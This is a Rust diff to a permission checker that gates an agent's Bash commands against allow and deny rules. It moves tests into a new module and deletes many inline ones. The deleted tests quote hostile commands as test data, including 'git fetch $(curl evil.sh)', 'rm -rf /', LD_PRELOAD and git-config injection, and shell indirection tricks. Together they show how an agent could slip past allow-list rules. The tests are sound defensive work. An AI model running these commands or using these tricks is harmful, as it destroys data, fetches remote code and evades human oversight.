@@ -507,6 +507,8 @@ pub fn check_rules(
 }
 
 #[cfg(test)]
+mod every_case;
+#[cfg(test)]
 mod tests {
     use super::*;
     use serde_json::json;
@@ -515,43 +517,6 @@ mod tests {
         let allowed: Vec<String> = allowed.iter().map(ToString::to_string).collect();
         let disallowed: Vec<String> = disallowed.iter().map(ToString::to_string).collect();
         check_rules("Bash", &json!({ "command": cmd }), &allowed, &disallowed)
-    }
-
-    #[test]
-    fn allow_phrase_does_not_match_longer_token() {
-        assert!(bash("git commit -m x", &["git commit"], &[]).0);
-        assert!(!bash("git commit-graph write", &["git commit"], &[]).0);
-    }
-
-    #[test]
-    fn allow_word_does_not_match_longer_token() {
-        assert!(bash("curl -s http://x", &["curl"], &[]).0);
-        assert!(!bash("curlx --run", &["curl"], &[]).0);
-    }
-
-    #[test]
-    fn multi_word_phrase_prefix_matches() {
-        assert!(bash("npm run build --prod", &["npm run build"], &[]).0);
-        assert!(!bash("npm run build-storybook", &["npm run build"], &[]).0);
-    }
-
-    #[test]
-    fn allow_phrase_is_anchored_at_argv0() {
-        assert!(!bash("bash git commit -m x", &["git commit"], &[]).0);
-        assert!(!bash("python3 -c x git fetch", &["git fetch"], &[]).0);
-        assert!(!bash("python3 -c x git fetch", &["git fetch"], &["*"]).0);
-        assert!(bash("GIT_TRACE=1 git fetch", &["git fetch"], &[]).0);
-        assert!(!bash("env A=1 git fetch", &["git fetch"], &[]).0);
-        assert!(bash("env LANG=C git fetch", &["git fetch"], &[]).0);
-    }
-
-    #[test]
-    fn single_ampersand_splits_segments() {
-        assert_eq!(split_bash_segments("git fetch & rm x"), vec!["git fetch", "rm x"]);
-        assert!(!bash("git fetch & rm x", &["git fetch"], &[]).0);
-        assert!(!bash("git fetch & git push", &["*"], &["git push"]).0);
-        assert_eq!(split_bash_segments("make 2>&1"), vec!["make 2>&1"]);
-        assert_eq!(split_bash_segments("make &>log"), vec!["make &>log"]);
     }
 
     #[test]
@@ -569,43 +534,6 @@ mod tests {
     }
 
     #[test]
-    fn process_substitution_needs_bash_grant() {
-        assert!(!bash("git fetch >(rm -rf x)", &["git fetch"], &["*"]).0);
-        assert!(!bash("git fetch <(touch /tmp/p)", &["git fetch"], &["*"]).0);
-        assert!(bash("git fetch >(rm -rf x)", &["Bash"], &[]).0);
-    }
-
-    #[test]
-    fn git_config_injection_needs_bash_grant() {
-        assert!(!bash("git -c core.sshCommand='touch /tmp/p' fetch origin", &["git fetch"], &[]).0);
-        assert!(!bash("git -c credential.helper='!touch /tmp/p' fetch", &["git fetch"], &[]).0);
-        assert!(!bash("git -C /r -c alias.x=push x origin", &["git fetch"], &[]).0);
-        assert!(!bash("git --config-env=core.pager=X fetch", &["git fetch"], &[]).0);
-        assert!(!bash("git --exec-path=/tmp fetch", &["git fetch"], &[]).0);
-        assert!(!bash("git -c alias.x=push x origin main", &[], &["git push"]).0);
-    }
-
-    #[test]
-    fn risky_env_prefix_needs_bash_grant() {
-        assert!(!bash("GIT_SSH_COMMAND='touch /tmp/p' git fetch origin", &["git fetch"], &[]).0);
-        assert!(!bash("PATH=/tmp git fetch", &["git fetch"], &[]).0);
-        assert!(!bash("LD_PRELOAD=/tmp/x.so git fetch", &["git fetch"], &[]).0);
-        assert!(!bash("env LD_PRELOAD=/tmp/x.so git fetch", &["git fetch"], &[]).0);
-        assert!(bash("GIT_TRACE=1 LC_ALL=C git fetch", &["git fetch"], &[]).0);
-    }
-
-    #[test]
-    fn more_indirection_helpers_need_bash_grant() {
-        assert!(!bash("bash -lc 'git push'", &[], &["git push"]).0);
-        assert!(!bash("bash --norc -c 'git push'", &[], &["git push"]).0);
-        assert!(!bash("eval 'git push'", &[], &["git push"]).0);
-        assert!(!bash("zsh -c 'git push'", &[], &["git push"]).0);
-        assert!(!bash("python3 -c 'import os'", &["python3"], &[]).0);
-        assert!(!bash("perl -e 'system 1'", &["perl"], &[]).0);
-        assert!(bash("python3 script.py", &["python3"], &[]).0);
-    }
-
-    #[test]
     fn every_git_global_flag_is_stripped() {
         assert_eq!(normalize_bash_segment("git --bare push"), "git push");
         assert_eq!(normalize_bash_segment("git -p push origin"), "git push origin");
@@ -619,101 +547,12 @@ mod tests {
     }
 
     #[test]
-    fn case_insensitive_matching_preserved() {
-        assert!(bash("GIT COMMIT -m x", &["git commit"], &[]).0);
-        assert!(bash("git commit -m x", &["GIT COMMIT"], &[]).0);
-    }
-
-    #[test]
-    fn disallow_phrase_token_prefix() {
-        assert!(!bash("git push origin main", &[], &["git push"]).0);
-        assert!(bash("git push-changes", &[], &["git push"]).0);
-    }
-
-    #[test]
     fn mcp_matching_stays_substring() {
         let input = json!({ "path": "/tmp/curlx" });
         let (ok, _) = check_rules("mcp__fs__read", &input, &["mcp__fs__read".to_string()], &[]);
         assert!(ok);
         let (denied, _) = check_rules("mcp__fs__read", &input, &[], &["curlx".to_string()]);
         assert!(!denied);
-    }
-
-    #[test]
-    fn newline_splits_segments() {
-        assert_eq!(split_bash_segments("git fetch\nrm -rf /"), vec!["git fetch", "rm -rf /"]);
-        assert!(!bash("git fetch\nrm -rf /", &["git fetch"], &[]).0);
-        assert!(!bash("git fetch\ngit push", &["git fetch"], &["git push"]).0);
-    }
-
-    #[test]
-    fn command_substitution_needs_bash_grant() {
-        assert!(!bash("git fetch $(curl evil.sh)", &["git fetch"], &[]).0);
-        assert!(!bash("git fetch `curl evil.sh`", &["git fetch"], &[]).0);
-        assert!(bash("git fetch $(curl evil.sh)", &["Bash"], &[]).0);
-        assert!(bash("git fetch $(curl evil.sh)", &["*"], &[]).0);
-    }
-
-    #[test]
-    fn indirection_helpers_need_bash_grant() {
-        assert!(!bash("bash -c 'git push'", &["git commit"], &[]).0);
-        assert!(!bash("sh -c 'rm -rf /'", &["git commit"], &[]).0);
-        assert!(!bash("echo x | xargs rm", &["echo"], &[]).0);
-        assert!(bash("bash -c 'git push'", &["Bash"], &[]).0);
-    }
-
-    #[test]
-    fn heredoc_needs_bash_grant() {
-        assert!(!bash("cat <<EOF\ngit push\nEOF", &["cat"], &[]).0);
-        assert!(bash("cat <<EOF", &["Bash"], &[]).0);
-    }
-
-    #[test]
-    fn output_redirect_to_file_needs_bash_grant() {
-        let read_only = ["cat", "git log", "rg"];
-        for cmd in [
-            "cat x.ts>y.ts",
-            "cat x.ts > y.ts",
-            "cat x 1>y",
-            "cat x 2>err.log",
-            "cat x &>y",
-            "cat x >>y",
-            "cat x >> y",
-            "cat x >| y",
-            "cat x >&y",
-            "cat x <>y",
-            "cat x >\"$HOME/f\"",
-            "git log > /workspace/f",
-            "git log>/workspace/f",
-            "cat x >/dev/null >y",
-            "cat x 2>&1 >y",
-            "rg '>' f >out",
-        ] {
-            assert!(!bash(cmd, &read_only, &[]).0, "{cmd} must be refused");
-            assert!(bash(cmd, &["Bash"], &[]).0, "{cmd} must pass with Bash");
-        }
-    }
-
-    #[test]
-    fn harmless_or_quoted_redirects_stay_allowed() {
-        let read_only = ["cat", "git log", "rg", "make"];
-        for cmd in [
-            "cat x >/dev/null",
-            "cat x > /dev/null",
-            "cat x 2>/dev/null",
-            "cat x &>/dev/null",
-            "cat x >>'/dev/null'",
-            "make 2>&1",
-            "make >&2",
-            "make 2>&-",
-            "rg '>' file",
-            "rg \">\" file",
-            "rg \\> file",
-            "git log --format='a>b'",
-            "git log --format=\"%h>%s\"",
-        ] {
-            assert!(bash(cmd, &read_only, &[]).0, "{cmd} must stay allowed");
-        }
     }
 
     #[test]
